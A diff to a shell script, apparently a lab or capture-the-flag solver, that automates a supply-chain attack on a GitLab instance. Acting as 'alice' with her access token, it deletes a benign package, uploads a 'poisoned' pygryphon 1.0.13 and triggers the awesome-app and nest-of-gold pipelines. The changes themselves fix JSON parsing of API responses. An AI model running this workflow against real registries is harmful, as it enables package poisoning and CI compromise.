@@ -113,7 +113,7 @@ EOF
 
 # --- 3. as alice: delete the benign package, then publish the poisoned 1.0.13 --------------------
 PKG_ID="$(curl -s -m 20 --header "PRIVATE-TOKEN: $ALICE_TOKEN" "$API/projects/$PYGRYPHON/packages" \
-          | sed -n 's/.*"id":\([0-9]*\).*/\1/p' | head -n1)"
+          | grep -oE '"id":[0-9]+' | head -n1 | grep -oE '[0-9]+')"
 [ -n "$PKG_ID" ] && curl -s -m 20 --header "PRIVATE-TOKEN: $ALICE_TOKEN" -X DELETE \
           "$API/projects/$PYGRYPHON/packages/$PKG_ID" >/dev/null 2>&1
 log "publishing the poisoned pygryphon 1.0.13 as alice..."
@@ -123,10 +123,12 @@ TWINE_NON_INTERACTIVE=1 "$VENV/bin/twine" upload \
   || fail "could not publish the poisoned pygryphon"
 
 # --- 4+5. trigger awesome-app, then nest-of-gold, waiting for each -------------------------------
-trigger() { api -X POST "$API/projects/$1/pipeline?ref=main" | sed -n 's/.*"id":\([0-9]*\).*/\1/p' | head -n1; }
+# The create-pipeline response is {"id":<pipeline id>,...,"user":{"id":<user id>,...}}: take the
+# FIRST "id" (top-level pipeline id), not the greedy last one (the triggering user's id).
+trigger() { api -X POST "$API/projects/$1/pipeline?ref=main" | grep -oE '"id":[0-9]+' | head -n1 | grep -oE '[0-9]+'; }
 wait_pipeline() {  # $1 project, $2 pipeline id
   while left; do
-    st="$(api "$API/projects/$1/pipelines/$2" | sed -n 's/.*"status":"\([a-z]*\)".*/\1/p')"
+    st="$(api "$API/projects/$1/pipelines/$2" | grep -oE '"status":"[a-z]+"' | head -n1 | cut -d'"' -f4)"
     [ "$st" = "success" ] && return 0
     [ "$st" = "failed" ] && return 1
     sleep 5
